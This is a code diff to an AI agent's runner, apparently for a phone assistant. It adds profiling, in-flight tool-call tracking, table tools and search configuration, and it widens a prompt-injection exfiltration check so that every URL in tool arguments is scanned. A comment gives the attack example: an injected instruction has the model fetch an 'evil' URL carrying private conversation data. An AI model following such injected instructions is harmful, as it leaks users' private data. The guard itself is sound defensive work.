@@ -10,15 +10,18 @@ import type { Store } from "./store";
 import { type AttachmentCache, type LLMResult, completeText, llmClient, parseJSONObject } from "./llm";
 import { classifyEffort, resolveEffort } from "./llm/effort";
 import type { MemoryService } from "./memory";
-import { loadMCPTools, serverTools } from "./tools";
-import { isDefaultSearchMCP, usesDefaultSearch } from "./defaults";
+import { clearMCPSessions, loadMCPTools, serverTools } from "./tools";
+import { Profiler, mark, span, summaryLine, withProfiler } from "./profile";
+import { defaultSearchMCPEnabled, isDefaultSearchMCP, usesDefaultSearch } from "./defaults";
+import { defaultExaSearchTool } from "./tools/search";
 import { bytesToBase64 } from "./secure";
 import { langOf, tr, trError } from "./i18n";
 
 /// 运行器需要的宿主能力（由 Durable Object 提供）
 export interface RunHost {
   env: Env;
-  userId: string;
+  /// 用户 ID；Durable Object 第一次收到请求时才知道，所以是函数
+  userId: () => string;
   store: Store;
   memory: MemoryService;
   secret(key: string): Promise<string>;
@@ -68,8 +71,11 @@ export class Runner {
   private callStarted = new Map<string, number>();
   private toolCache = new Map<string, { tools: AgentToolDef[]; at: number }>();
   /// 配置或设备工具变化后调用：下一步重新组装工具列表
-  invalidateTools() { this.toolCache.clear(); }
+  /// 工具变了时重新组装；mcp：用户改了配置，MCP 连接（缓存的工具列表、最近的失败）也重新来
+  invalidateTools(mcp = false) { this.toolCache.clear(); if (mcp) clearMCPSessions(); }
   private blobCache = new Map<string, { b64?: string; text?: string }>();
+  /// 用户确认后正在执行的服务端工具调用（callId → 所属对话、取消用的信号）
+  private inflight = new Map<string, { convId: string; abort: AbortController }>();
   private sliceDeadline = 0;
 
   constructor(private h: RunHost) {}
@@ -102,7 +108,9 @@ export class Runner {
     let conv = this.store.conversation(convId);
     if (!conv) {
       const n = user.context?.note;
-      conv = this.store.createConversation(convId, this.t("新对话"), n?.id && n.path ? { kind: "note", id: n.id, path: n.path, via: user.context?.source === "home" ? "home" : "note" } : null);
+      const tb = user.context?.table;
+      conv = this.store.createConversation(convId, this.t("新对话"), n?.id && n.path ? { kind: "note", id: n.id, path: n.path, via: user.context?.source === "home" ? "home" : "note" }
+        : tb?.id ? { kind: "table", id: tb.id, path: tb.name || tb.id } : null);
       this.h.emit({ type: "conversation", conversation: conv });
     }
     user.role = "user";
@@ -136,6 +144,7 @@ export class Runner {
   cancel(convId: string) {
     const a = this.active.get(convId);
     a?.abort.abort(new Error("cancelled"));
+    for (const [id, x] of this.inflight) if (x.convId === convId) { x.abort.abort(new Error("cancelled")); this.inflight.delete(id); }
     const run = this.store.run(convId);
     if (run) {
       // 已经拿到的结果照常写入；没有结果的调用由 prepare() 补「已取消」
@@ -174,19 +183,30 @@ export class Runner {
       this.afterPendingChange(run);
       return { ok: true };
     }
-    // 确认后在后台执行（可能耗时），先把状态改回运行中
+    // 确认后在后台执行（可能耗时），先把状态改回运行中。执行期间这个调用既不在 pending 里也还没有结果：
+    // 记在 inflight 里，其他调用先完成时不能就此继续下一步（afterPendingChange 会等它）
     run.status = this.t("调用工具 {name}…", { name: p.name });
     this.store.saveRun(run);
     this.h.emit({ type: "run", convId, run });
-    const tools = await this.tools(convId, run);
-    const tool = tools.find((t) => t.name === p.name);
-    const call: ToolCall = { id: p.callId, name: p.name, arguments: p.arguments };
+    const abort = new AbortController();
+    this.inflight.set(callId, { convId, abort });
+    let res: ToolOutput;
+    let tool: AgentToolDef | undefined;
     const t0 = Date.now();
-    const out = tool ? await this.runServerTool(tool, call, convId, new AbortController().signal)
-                     : { text: `未知工具：${p.name}`, isError: true };
-    const res: ToolOutput = out === DELEGATE ? { text: "这个操作需要在手机上完成，请重试。", isError: true } : out;
+    try {
+      const tools = await this.tools(convId, run);
+      tool = tools.find((t) => t.name === p.name);
+      const call: ToolCall = { id: p.callId, name: p.name, arguments: p.arguments };
+      const out = tool ? await this.runServerTool(tool, call, convId, abort.signal)
+                       : { text: `未知工具：${p.name}`, isError: true };
+      res = out === DELEGATE ? { text: "这个操作需要在手机上完成，请重试。", isError: true } : out;
+    } catch (e) {
+      res = { text: `工具执行出错：${(e as Error)?.message ?? e}`, isError: true };
+    } finally {
+      this.inflight.delete(callId);
+    }
     const fresh = this.store.run(convId);
-    if (!fresh) return { ok: true };
+    if (!fresh || abort.signal.aborted) return { ok: true };
     fresh.results[callId] = { text: truncate(res.text), isError: !!res.isError, files: res.files ?? null };
     if (tool?.untrusted) fresh.tainted = true;
     this.logTool(fresh, p.name, "server", Date.now() - t0, !!res.isError);
@@ -194,8 +214,13 @@ export class Runner {
     return { ok: true };
   }
 
+  /// 这一步里还没有结果、也不在 pending 里的调用（确认后正在执行的）
+  private executing(run: RunRecord): string[] {
+    return run.calls.filter((c) => !run.results[c.id] && !run.pending.some((p) => p.callId === c.id)).map((c) => c.id);
+  }
+
   private afterPendingChange(run: RunRecord) {
-    if (run.pending.length === 0) {
+    if (run.pending.length === 0 && this.executing(run).length === 0) {
       this.flushResults(run);
       run.state = "running";
       run.status = this.t("思考中…");
@@ -216,6 +241,15 @@ export class Runner {
     // 时间片用完后不再启动新的（已让出的任务由下一次 alarm 接手）
     if (Date.now() > this.sliceDeadline) return [...this.active.values()].map((a) => a.promise);
     for (const run of this.store.runs()) {
+      // 等确认的任务：确认后正在执行的调用如果不在这个进程里（服务重启了），记为中断，任务继续
+      if (run.state !== "running" && run.pending.length === 0) {
+        const lost = this.executing(run).filter((id) => !this.inflight.has(id));
+        if (lost.length) {
+          for (const id of lost) run.results[id] = { text: "工具执行被中断（服务重启），没有拿到结果。如有需要请重试。", isError: true };
+          this.afterPendingChange(run);
+        }
+        continue;
+      }
       if (run.state !== "running" || this.active.has(run.convId)) continue;
       this.recover(run);
       const abort = new AbortController();
@@ -241,15 +275,30 @@ export class Runner {
   }
 
   private async drive(convId: string, signal: AbortSignal) {
+    // 分段耗时：这一次执行（一个时间片）里的各段记到运行记录的 phases
+    const logId = this.store.run(convId)?.logId;
+    const log = logId ? this.store.runLog(logId) : null;
+    const prof = new Profiler(log?.startedAt ?? Date.now());
+    if (log && !log.phases?.length) mark(prof, "排队", log.startedAt, Date.now() - log.startedAt);
     try {
-      await this.loop(convId, signal);
+      await withProfiler(prof, () => this.loop(convId, signal));
     } catch (e) {
       if (!signal.aborted) {
         console.error("run failed", e);
         this.note(convId, `任务出错：${(e as Error)?.message ?? e}`);
         this.finish(convId, "error", String((e as Error)?.message ?? e));
       }
+    } finally {
+      if (logId && prof.phases.length) this.savePhases(logId, prof);
     }
+  }
+
+  /// 把这一次执行记下的分段追加到运行记录；这一轮已经结束时在日志里打一行汇总
+  private savePhases(logId: string, prof: Profiler) {
+    this.updateLog(logId, (l) => {
+      l.phases = [...(l.phases ?? []), ...prof.phases].slice(0, 400);
+      if (l.endedAt) console.log(summaryLine(l.id, l.endedAt - l.startedAt, l.phases));
+    });
   }
 
   // MARK: 主循环
@@ -271,11 +320,12 @@ export class Runner {
     // 本轮的动态上下文（时间、召回的记忆）写进触发这一轮的用户消息，只算一次。
     // 系统提示和历史因此保持不变，模型服务的前缀缓存可以命中。记忆检索和工具加载同时进行
     const trigger = this.lastUserMessage(convId);
-    if (trigger && trigger.contextBlock == null) {
-      this.setStatus(run, "回忆中…");
+    if (trigger && trigger.contextBlock == null) await span("准备", async () => {
+      this.setStatus(run!, "回忆中…");
       const [recall] = await Promise.all([
-        this.h.memory.recall(convId, this.recallQuery(convId)).catch(() => undefined),
-        this.tools(convId, run),
+        span("召回记忆", () => this.h.memory.recall(convId, this.recallQuery(convId)),
+          (r) => `${r.memories.length} 条记忆，${r.chunks.length} 段资料${r.degraded ? `；${r.degraded}` : ""}`).catch(() => undefined),
+        span("加载工具", () => this.tools(convId, run!), (t) => `${t.length} 个`),
       ]);
       let block = `用户当前本地时间：${this.nowText()}（时区 ${this.timeZone()}）`;
       if (trigger.origin === "scheduled") block += "\n这条消息由用户设定的定时任务自动发出，用户此刻可能不在手机前：直接完成任务、给出结果，不要向用户提问。";
@@ -283,13 +333,13 @@ export class Runner {
       if (rs) block += "\n\n" + rs;
       if (trigger.context && this.h.pageContext) {
         const before = this.store.messages(convId).filter((m) => m.id !== trigger.id);
-        const pc = await this.h.pageContext(trigger.context, before).catch((e) => `（没能读取当前页面的内容：${(e as Error).message}）`);
+        const pc = await span("读取当前页面", () => this.h.pageContext!(trigger.context!, before)).catch((e) => `（没能读取当前页面的内容：${(e as Error).message}）`);
         if (pc) block += "\n\n" + pc;
       }
       let extra: Attachment[] = [];
       if (trigger.context?.files?.length && this.h.pageFiles) {
-        this.setStatus(run, "读取附件…");
-        const f = await this.h.pageFiles(trigger.context).catch((e) => ({ attachments: [], errors: [(e as Error).message] }));
+        this.setStatus(run!, "读取附件…");
+        const f = await span("读取附件", () => this.h.pageFiles!(trigger.context!)).catch((e) => ({ attachments: [], errors: [(e as Error).message] }));
         extra = f.attachments;
         if (f.errors.length) block += `\n\n有的附件没能读取：${f.errors.join("；")}`;
       }
@@ -300,8 +350,9 @@ export class Runner {
         this.store.upsertMessage(convId, fresh);
         if (extra.length) this.h.emit({ type: "message", convId, message: fresh }); // 各端显示这条消息带上的附件
       }
-    }
+    });
     const tools = await this.tools(convId, run);
+    let stepNo = this.store.runLog(run.logId ?? "")?.steps ?? 0;
     const specs = tools.map((t) => ({ name: t.name, description: t.description, schema: t.schema }));
 
     for (;;) {
@@ -317,9 +368,11 @@ export class Runner {
       this.drainQueued(convId);
 
       this.setStatus(run, "思考中…");
-      const history = await this.context(convId, provider, signal);
-      const system = this.systemPrompt(convId, tools.length > 0);
-      const attachments = await this.attachmentCache(history);
+      stepNo += 1;
+      const { history, system, attachments } = await span(`第 ${stepNo} 步：组装请求`, async () => {
+        const history = await this.context(convId, provider, signal);
+        return { history, system: this.systemPrompt(convId, tools.length > 0), attachments: await this.attachmentCache(history) };
+      });
       // 思考强度：按触发这一轮的用户消息判断（插话后按插话的那条）；之后处理工具结果的各步沿用同一档
       const trig = this.lastUserMessage(convId);
       const effort = resolveEffort(provider,
@@ -332,18 +385,24 @@ export class Runner {
 
       let result: LLMResult;
       let streamed = "";
+      let thought = 0;
       const t0 = Date.now();
       let firstToken: number | null = null;
       try {
-        result = await client.complete({
+        result = await span(`第 ${stepNo} 步：模型`, () => client.complete({
           system, messages: history, tools: specs, attachments, signal, effort,
           onDelta: (d) => {
             if (firstToken === null) firstToken = Date.now() - t0;
+            // at：这段文字之前已经输出了多少（客户端中途连上或漏了一段时据此判断能不能接上）
+            const at = d.kind === "text" ? streamed.length : thought;
             if (d.kind === "text") streamed += d.text;
-            this.h.emit({ type: "delta", convId, messageId: placeholder.id, [d.kind === "text" ? "text" : "reasoning"]: d.text }, false);
+            else thought += d.text.length;
+            this.h.emit({ type: "delta", convId, messageId: placeholder.id, [d.kind === "text" ? "text" : "reasoning"]: d.text, at }, false);
           },
-        });
+        }), (r) => `首字 ${firstToken ?? "—"}ms，输出 ${r.usage?.output ?? "?"} tokens${r.toolCalls.length ? `，调用 ${r.toolCalls.length} 个工具` : ""}`);
       } catch (e) {
+        // 对话已经被删掉（删除时会中断任务）：什么都不写，免得留下没有对话的消息
+        if (signal.aborted && !this.store.conversation(convId)) return;
         // 中断时保留已经输出的文字（按普通文本保存，下次回传不带原始 blocks）
         if (streamed) {
           const partial = { ...placeholder, text: streamed, sourceFormat: null };
@@ -388,7 +447,7 @@ export class Runner {
       run.results = {};
       run.pending = [];
       this.store.saveRun(run);
-      await this.executeCalls(run, tools, signal);
+      await span(`第 ${stepNo} 步：工具`, () => this.executeCalls(run!, tools, signal));
       if (signal.aborted) return;
       run = this.store.run(convId);
       if (!run) return;
@@ -427,11 +486,15 @@ export class Runner {
         continue;
       }
       const guarded = !!tool.sideEffect && tainted;
-      // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）
+      // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）。
+      // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查
       let exfil: string | null = null;
-      if (tainted && !tool.sideEffect && call.name === "fetch_webpage") {
+      if (tainted && !tool.sideEffect) {
         knownHosts ??= this.knownHosts(run.convId);
-        exfil = exfilRisk(String(args.url ?? ""), knownHosts);
+        for (const u of urlsIn(args)) {
+          exfil = exfilRisk(u, knownHosts);
+          if (exfil) break;
+        }
       }
       const confirm = s.confirmAllTools || guarded || !!exfil || !!tool.needsApproval?.(args);
       const detail = (guarded ? this.t("⚠️ 这一轮读取过网页或外部内容，为防止其中夹带的指令，有副作用的操作需要你确认。") + "\n\n" : "")
@@ -449,7 +512,7 @@ export class Runner {
       jobs.push((async () => {
         this.setStatus(run, `调用工具 ${call.name}…`);
         const t0 = Date.now();
-        const out = await this.runServerTool(tool, call, run.convId, signal);
+        const out = await span(`工具 ${call.name}`, () => this.runServerTool(tool, call, run.convId, signal));
         if (out !== DELEGATE) this.logTool(run, call.name, "server", Date.now() - t0, !!out.isError, false);
         if (out === DELEGATE) {
           run.pending.push({ callId: call.id, name: call.name, arguments: call.arguments, kind: "client_tool", confirm: false, detail: prettyArgs(call.arguments), ...this.device(call.name, run.convId) });
@@ -497,7 +560,7 @@ export class Runner {
 
   private toolContext(convId: string, signal: AbortSignal): ToolContext {
     return {
-      env: this.h.env, userId: this.h.userId, convId, config: this.config,
+      env: this.h.env, userId: this.h.userId(), convId, config: this.config,
       secret: (k) => this.h.secret(k),
       saveFile: (b, f, m) => this.h.saveFile(b, f, m),
       signal,
@@ -665,12 +728,20 @@ export class Runner {
     }
     // 预置的免费搜索 MCP（Exa / Parallel）只在没有配置搜索服务时使用；能用时不再提供只会报「没有配置」的 search_web
     const fallbackSearch = usesDefaultSearch(cfg);
-    const servers = (cfg.mcpServers ?? []).filter((s) => s.enabled && s.url && (fallbackSearch || !isDefaultSearchMCP(s)));
+    // 服务器配了 Exa Key 时，没有搜索服务的账号用它走 Exa 搜索接口（search_web），不再连免 Key 的 Exa MCP
+    const env = this.h.env;
+    const exaKey = fallbackSearch && defaultSearchMCPEnabled(env) ? (env.DEFAULT_EXA_API_KEY ?? "").trim() : "";
+    if (exaKey) {
+      const i = list.findIndex((t) => t.name === "search_web");
+      if (i >= 0) list[i] = defaultExaSearchTool(exaKey);
+    }
+    const servers = (cfg.mcpServers ?? []).filter((s) => s.enabled && s.url && (fallbackSearch || !isDefaultSearchMCP(s))
+      && !(exaKey && isDefaultSearchMCP(s) && /^https:\/\/mcp\.exa\.ai\//i.test(s.url.trim())));
     if (servers.length) {
       this.setStatus(run, "连接 MCP 服务器…");
       const { tools, errors, defaultSearchTools } = await loadMCPTools(servers, (k) => this.h.secret(k));
       errors.forEach((e) => this.note(convId, e));
-      if (defaultSearchTools > 0) {
+      if (defaultSearchTools > 0 && !exaKey) {
         const i = list.findIndex((t) => t.name === "search_web");
         if (i >= 0) { list.splice(i, 1); names.delete("search_web"); }
       }
@@ -707,6 +778,7 @@ export class Runner {
 - 信息不足且无法通过工具获得时，再向用户提问。
 - 系统会在每轮对话后自动整理记忆；用户明确要求记住、修改或忘掉某事时，用 memory_save / memory_update / memory_delete。
 - 记忆只存关于用户本人的事（身份、偏好、对你的要求、习惯、私人看法、近期状态）。关于人、组织、项目的客观事实写进笔记页面：先用 note_search 找到对应页面，再用 note_append / note_edit 写进对应的小节（注明日期），没有页面时用 note_create 新建。
+- 结构相同、要长期累积的记录（开销、客户、订单、库存、读书清单等）放在表格里：用 table_list 看有哪些表，table_insert / table_update 写入；问到数量、合计、平均、筛选时用 table_query（可以分组汇总）算出准确数字，不要凭记忆估算。
 - 用户要 Word、Excel、PPT、PDF 等文件时，用 create_file 生成，文件会直接显示在对话里，回复中简要说明即可，不必重复全文。
 - 涉及“附近”“到某地多久”等位置问题时，先用定位和地图工具获取真实信息。日历、提醒事项、定位、剪贴板等工具在用户手机上执行，可能需要等用户确认。
 - 用户消息开头的 <context>…</context> 由系统附加（发送时的本地时间、可能相关的记忆），不是用户写的；回答时以最新一条的时间为准。
@@ -738,6 +810,7 @@ How to work:
 - Ask the user only when information is missing and no tool can provide it.
 - Memory is updated automatically after each turn; when the user explicitly asks you to remember, change or forget something, use memory_save / memory_update / memory_delete.
 - Memory is only for things about the user themselves (identity, preferences, requests to you, habits, personal opinions, short-term status). Objective facts about people, organizations and projects go into note pages: find the page with note_search, then add them to the matching section with note_append / note_edit (with the date); if there is no page, create one with note_create.
+- Records of the same shape that keep growing (expenses, customers, orders, inventory, reading lists…) belong in tables: see what exists with table_list and write with table_insert / table_update. For counts, totals, averages and filtering use table_query (it can group and aggregate) to get exact numbers instead of estimating.
 - When the user wants a Word, Excel, PowerPoint or PDF file, create it with create_file. The file shows up in the chat, so just describe it briefly instead of repeating the content.
 - For questions like "nearby" or "how long to get there", get real data from the location and map tools first. Calendar, reminders, location and clipboard tools run on the user's phone and may need the user's confirmation.
 - The <context>…</context> at the start of user messages is added by the system (local time when sent, possibly relevant memories); the user did not write it. Use the time in the latest one.
@@ -856,9 +929,16 @@ Time zone: ${this.timeZone()}`;
       if (!bytes) { this.blobCache.set(n.key, {}); return; }
       this.blobCache.set(n.key, n.asText ? { text: new TextDecoder().decode(bytes) } : { b64: bytesToBase64(bytes) });
     }));
-    if (this.blobCache.size > 200) {
-      // 简单限制内存：超过 200 个就清掉最早的
-      for (const k of [...this.blobCache.keys()].slice(0, this.blobCache.size - 200)) this.blobCache.delete(k);
+    // 限制内存：按大小（base64 / 文字的字符数）合计不超过 BLOB_CACHE_CHARS，先清最早的；这一轮要用的留着
+    const needed = new Set(need.map((n) => n.key));
+    const sizeOf = (v: { text?: string; b64?: string }) => (v.text?.length ?? 0) + (v.b64?.length ?? 0);
+    let total = 0;
+    for (const v of this.blobCache.values()) total += sizeOf(v);
+    for (const [k, v] of this.blobCache) {
+      if (total <= BLOB_CACHE_CHARS && this.blobCache.size <= 200) break;
+      if (needed.has(k)) continue;
+      total -= sizeOf(v);
+      this.blobCache.delete(k);
     }
     return {
       base64: (k) => this.blobCache.get(k)?.b64,
@@ -953,6 +1033,22 @@ function shrinkOldToolResults(history: ChatMessage[]): ChatMessage[] {
 }
 
 /// 被注入后，模型可能被指示访问带有对话内容的网址。返回风险说明；看起来正常时返回 null
+/// 附件内容缓存的上限（字符数，约 64 MB）
+const BLOB_CACHE_CHARS = 64_000_000;
+
+/// 工具参数里出现的所有 http(s) 网址（字符串值里任何位置，嵌套对象和数组也算）
+export function urlsIn(v: unknown, out: string[] = [], depth = 0): string[] {
+  if (depth > 6 || out.length >= 20) return out;
+  if (typeof v === "string") {
+    for (const m of v.matchAll(/https?:\/\/[^\s"'<>()\[\]{}]+/gi)) out.push(m[0]);
+  } else if (Array.isArray(v)) {
+    for (const x of v) urlsIn(x, out, depth + 1);
+  } else if (v && typeof v === "object") {
+    for (const x of Object.values(v)) urlsIn(x, out, depth + 1);
+  }
+  return out;
+}
+
 export function exfilRisk(raw: string, knownHosts: Set<string>): string | null {
   let url: URL;
   try { url = new URL(raw); } catch { return null; }
